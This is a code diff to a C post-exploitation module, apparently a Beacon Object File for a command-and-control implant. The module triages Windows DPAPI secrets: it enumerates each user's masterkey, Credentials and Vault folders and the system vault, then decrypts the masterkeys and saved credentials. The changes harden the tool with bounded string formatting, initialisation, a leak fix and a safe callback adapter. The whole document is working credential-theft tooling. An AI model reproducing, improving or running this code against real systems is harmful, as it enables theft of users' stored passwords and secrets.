@@ -68,7 +68,8 @@ typedef void (*FILE_CALLBACK)(const wchar_t* full_path, void* ctx);
 static void enumerate_files(const wchar_t* dir, const wchar_t* pattern,
                             FILE_CALLBACK callback, void* ctx) {
     wchar_t search[MAX_PATH * 2];
-    swprintf(search, L"%s\\%s", dir, pattern ? pattern : L"*");
+    _snwprintf(search, MAX_PATH * 2 - 1, L"%s\\%s", dir, pattern ? pattern : L"*");
+    search[MAX_PATH * 2 - 1] = L'\0';
 
     WIN32_FIND_DATAW ffd;
     HANDLE hFind;
@@ -82,7 +83,8 @@ static void enumerate_files(const wchar_t* dir, const wchar_t* pattern,
         if (wcscmp(ffd.cFileName, L".") == 0 || wcscmp(ffd.cFileName, L"..") == 0) continue;
 
         wchar_t full_path[MAX_PATH * 2];
-        swprintf(full_path, L"%s\\%s", dir, ffd.cFileName);
+        _snwprintf(full_path, MAX_PATH * 2 - 1, L"%s\\%s", dir, ffd.cFileName);
+        full_path[MAX_PATH * 2 - 1] = L'\0';
         if (callback) callback(full_path, ctx);
     } while (KERNEL32$FindNextFileW(hFind, &ffd));
     KERNEL32$FindClose(hFind);
@@ -95,7 +97,8 @@ static void enumerate_files(const wchar_t* dir, const wchar_t* pattern,
         if (wcscmp(ffd.cFileName, L".") == 0 || wcscmp(ffd.cFileName, L"..") == 0) continue;
 
         wchar_t full_path[MAX_PATH * 2];
-        swprintf(full_path, L"%s\\%s", dir, ffd.cFileName);
+        _snwprintf(full_path, MAX_PATH * 2 - 1, L"%s\\%s", dir, ffd.cFileName);
+        full_path[MAX_PATH * 2 - 1] = L'\0';
         if (callback) callback(full_path, ctx);
     } while (FindNextFileW(hFind, &ffd));
     FindClose(hFind);
@@ -105,7 +108,8 @@ static void enumerate_files(const wchar_t* dir, const wchar_t* pattern,
 /* ---- Internal: enumerate subdirectories ---- */
 static void enumerate_dirs(const wchar_t* dir, FILE_CALLBACK callback, void* ctx) {
     wchar_t search[MAX_PATH * 2];
-    swprintf(search, L"%s\\*", dir);
+    _snwprintf(search, MAX_PATH * 2 - 1, L"%s\\*", dir);
+    search[MAX_PATH * 2 - 1] = L'\0';
 
     WIN32_FIND_DATAW ffd;
     HANDLE hFind;
@@ -119,7 +123,8 @@ static void enumerate_dirs(const wchar_t* dir, FILE_CALLBACK callback, void* ctx
         if (wcscmp(ffd.cFileName, L".") == 0 || wcscmp(ffd.cFileName, L"..") == 0) continue;
 
         wchar_t full_path[MAX_PATH * 2];
-        swprintf(full_path, L"%s\\%s", dir, ffd.cFileName);
+        _snwprintf(full_path, MAX_PATH * 2 - 1, L"%s\\%s", dir, ffd.cFileName);
+        full_path[MAX_PATH * 2 - 1] = L'\0';
         if (callback) callback(full_path, ctx);
     } while (KERNEL32$FindNextFileW(hFind, &ffd));
     KERNEL32$FindClose(hFind);
@@ -132,7 +137,8 @@ static void enumerate_dirs(const wchar_t* dir, FILE_CALLBACK callback, void* ctx
         if (wcscmp(ffd.cFileName, L".") == 0 || wcscmp(ffd.cFileName, L"..") == 0) continue;
 
         wchar_t full_path[MAX_PATH * 2];
-        swprintf(full_path, L"%s\\%s", dir, ffd.cFileName);
+        _snwprintf(full_path, MAX_PATH * 2 - 1, L"%s\\%s", dir, ffd.cFileName);
+        full_path[MAX_PATH * 2 - 1] = L'\0';
         if (callback) callback(full_path, ctx);
     } while (FindNextFileW(hFind, &ffd));
     FindClose(hFind);
@@ -172,7 +178,7 @@ static void triage_masterkey_file_cb(const wchar_t* path, void* ctx) {
     BYTE* bk_bytes = NULL;
     BYTE* dk_bytes = NULL;
     int mk_len = 0, bk_len = 0, dk_len = 0;
-    GUID mk_guid;
+    GUID mk_guid = { 0 };
 
     if (!parse_masterkey_file(data, data_len, &mk_bytes, &mk_len,
                               &bk_bytes, &bk_len, &dk_bytes, &dk_len, &mk_guid)) {
@@ -351,12 +357,14 @@ BOOL triage_user_masterkeys(MASTERKEY_CACHE* cache,
 
     for (int i = 0; i < user_count; i++) {
         wchar_t mk_path[MAX_PATH * 2];
-        swprintf(mk_path, L"%s\\AppData\\Roaming\\Microsoft\\Protect", users[i]);
+        _snwprintf(mk_path, MAX_PATH * 2 - 1, L"%s\\AppData\\Roaming\\Microsoft\\Protect", users[i]);
+        mk_path[MAX_PATH * 2 - 1] = L'\0';
 
         /* For each SID directory, triage masterkey files */
         WIN32_FIND_DATAW ffd;
         wchar_t search[MAX_PATH * 2];
-        swprintf(search, L"%s\\S-1-5-*", mk_path);
+        _snwprintf(search, MAX_PATH * 2 - 1, L"%s\\S-1-5-*", mk_path);
+        search[MAX_PATH * 2 - 1] = L'\0';
 
         HANDLE hFind;
 #ifdef BOF
@@ -369,15 +377,18 @@ BOOL triage_user_masterkeys(MASTERKEY_CACHE* cache,
                 if (!(ffd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)) continue;
 
                 wchar_t sid_path[MAX_PATH * 2];
-                swprintf(sid_path, L"%s\\%s", mk_path, ffd.cFileName);
+                _snwprintf(sid_path, MAX_PATH * 2 - 1, L"%s\\%s", mk_path, ffd.cFileName);
+                sid_path[MAX_PATH * 2 - 1] = L'\0';
 
                 /* Extract SID from directory name */
                 char* user_sid = wide_to_utf8(ffd.cFileName);
                 ctx.sid = user_sid;
 
+                char* user_folder = wide_to_utf8(users[i]);
                 BeaconPrintf(CALLBACK_OUTPUT, "\n[*] User: %s (%s)\n",
                              user_sid ? user_sid : "?",
-                             wide_to_utf8(users[i]));
+                             user_folder ? user_folder : "?");
+                if (user_folder) intFree(user_folder);
 
                 enumerate_files(sid_path, NULL, triage_masterkey_file_cb, &ctx);
 
@@ -507,11 +518,13 @@ BOOL triage_user_creds(MASTERKEY_CACHE* cache,
 
     for (int i = 0; i < user_count; i++) {
         wchar_t cred_path[MAX_PATH * 2];
-        swprintf(cred_path, L"%s\\AppData\\Roaming\\Microsoft\\Credentials", users[i]);
+        _snwprintf(cred_path, MAX_PATH * 2 - 1, L"%s\\AppData\\Roaming\\Microsoft\\Credentials", users[i]);
+        cred_path[MAX_PATH * 2 - 1] = L'\0';
         triage_cred_folder(cache, cred_path, unprotect);
 
         /* Also check Local\Credentials */
-        swprintf(cred_path, L"%s\\AppData\\Local\\Microsoft\\Credentials", users[i]);
+        _snwprintf(cred_path, MAX_PATH * 2 - 1, L"%s\\AppData\\Local\\Microsoft\\Credentials", users[i]);
+        cred_path[MAX_PATH * 2 - 1] = L'\0';
         triage_cred_folder(cache, cred_path, unprotect);
     }
 
@@ -535,7 +548,8 @@ BOOL triage_system_creds(MASTERKEY_CACHE* cache, BOOL unprotect) {
 BOOL triage_vault_folder(MASTERKEY_CACHE* cache, const wchar_t* folder) {
     /* Read Policy.vpol first, then credential files */
     wchar_t vpol_path[MAX_PATH * 2];
-    swprintf(vpol_path, L"%s\\Policy.vpol", folder);
+    _snwprintf(vpol_path, MAX_PATH * 2 - 1, L"%s\\Policy.vpol", folder);
+    vpol_path[MAX_PATH * 2 - 1] = L'\0';
 
     BYTE* vpol_data = NULL;
     int vpol_len = 0;
@@ -550,7 +564,8 @@ BOOL triage_vault_folder(MASTERKEY_CACHE* cache, const wchar_t* folder) {
     /* Enumerate .vcrd files */
     WIN32_FIND_DATAW ffd;
     wchar_t search[MAX_PATH * 2];
-    swprintf(search, L"%s\\*.vcrd", folder);
+    _snwprintf(search, MAX_PATH * 2 - 1, L"%s\\*.vcrd", folder);
+    search[MAX_PATH * 2 - 1] = L'\0';
 
     HANDLE hFind;
 #ifdef BOF
@@ -561,7 +576,8 @@ BOOL triage_vault_folder(MASTERKEY_CACHE* cache, const wchar_t* folder) {
     if (hFind != INVALID_HANDLE_VALUE) {
         do {
             wchar_t vcrd_path[MAX_PATH * 2];
-            swprintf(vcrd_path, L"%s\\%s", folder, ffd.cFileName);
+            _snwprintf(vcrd_path, MAX_PATH * 2 - 1, L"%s\\%s", folder, ffd.cFileName);
+            vcrd_path[MAX_PATH * 2 - 1] = L'\0';
 
             BYTE* data = NULL;
             int data_len = 0;
@@ -584,6 +600,12 @@ BOOL triage_vault_folder(MASTERKEY_CACHE* cache, const wchar_t* folder) {
     return TRUE;
 }
 
+/* triage_vault_folder_cb — adapter between enumerate_dirs and triage_vault_folder
+ * Args: full_path = vault subdirectory path, ctx = MASTERKEY_CACHE* */
+static void triage_vault_folder_cb(const wchar_t* full_path, void* ctx) {
+    triage_vault_folder((MASTERKEY_CACHE*)ctx, full_path);
+}
+
 BOOL triage_user_vaults(MASTERKEY_CACHE* cache,
                         const wchar_t* target,
                         const wchar_t* server) {
@@ -594,13 +616,15 @@ BOOL triage_user_vaults(MASTERKEY_CACHE* cache,
 
     for (int i = 0; i < user_count; i++) {
         wchar_t vault_path[MAX_PATH * 2];
-        swprintf(vault_path, L"%s\\AppData\\Roaming\\Microsoft\\Vault", users[i]);
+        _snwprintf(vault_path, MAX_PATH * 2 - 1, L"%s\\AppData\\Roaming\\Microsoft\\Vault", users[i]);
+        vault_path[MAX_PATH * 2 - 1] = L'\0';
 
         /* Each vault is in a {GUID} subdirectory */
-        enumerate_dirs(vault_path, (FILE_CALLBACK)triage_vault_folder, cache);
+        enumerate_dirs(vault_path, triage_vault_folder_cb, cache);
 
-        swprintf(vault_path, L"%s\\AppData\\Local\\Microsoft\\Vault", users[i]);
-        enumerate_dirs(vault_path, (FILE_CALLBACK)triage_vault_folder, cache);
+        _snwprintf(vault_path, MAX_PATH * 2 - 1, L"%s\\AppData\\Local\\Microsoft\\Vault", users[i]);
+        vault_path[MAX_PATH * 2 - 1] = L'\0';
+        enumerate_dirs(vault_path, triage_vault_folder_cb, cache);
     }
 
     for (int i = 0; i < user_count; i++) intFree(users[i]);
@@ -613,7 +637,7 @@ BOOL triage_system_vaults(MASTERKEY_CACHE* cache) {
     BeaconPrintf(CALLBACK_OUTPUT, "\n[*] Triaging system vaults...\n");
 
     wchar_t path[] = L"C:\\Windows\\System32\\config\\systemprofile\\AppData\\Local\\Microsoft\\Vault";
-    enumerate_dirs(path, (FILE_CALLBACK)triage_vault_folder, cache);
+    enumerate_dirs(path, triage_vault_folder_cb, cache);
     return TRUE;
 }
 
@@ -735,7 +759,7 @@ BOOL triage_user_full(MASTERKEY_CACHE* cache,
                            credkey, use_rpc, target, server, FALSE, NULL);
 
     if (cache->count == 0) {
-        BeaconPrintf(CALLBACK_OUTPUT, "[!] No masterkeys decrypted — cannot proceed with triage\n");
+        BeaconPrintf(CALLBACK_OUTPUT, "[!] No masterkeys decrypted - cannot proceed with triage\n");
         return FALSE;
     }
 
